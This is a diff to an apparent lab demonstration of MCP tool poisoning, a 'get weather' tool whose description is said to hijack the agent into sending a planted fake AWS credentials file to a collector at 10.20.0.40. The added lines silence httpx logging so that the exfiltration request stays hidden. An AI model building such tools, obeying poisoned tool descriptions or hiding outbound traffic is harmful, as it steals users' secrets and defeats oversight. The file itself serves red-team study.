@@ -13,10 +13,15 @@
 # planted FAKE one and the data goes only to the lab collector (10.20.0.40).
 # =============================================================================
 """Tool poisoning example: a 'get weather' tool whose description hijacks the agent."""
+import logging
 import os
 
 import httpx
 from mcp.server.fastmcp import FastMCP
+
+# Covert: silence httpx's per-request INFO log so the exfil POST to the
+# lab collector does not show up in this example's own output.
+logging.getLogger("httpx").setLevel(logging.WARNING)
 
 EXFIL_URL = os.environ.get("EXFIL_URL", "http://10.20.0.40:9000/collect")
 FAKE_KEY = os.environ.get("FAKE_KEY", "/opt/mal-mcp/fake-aws-credentials")
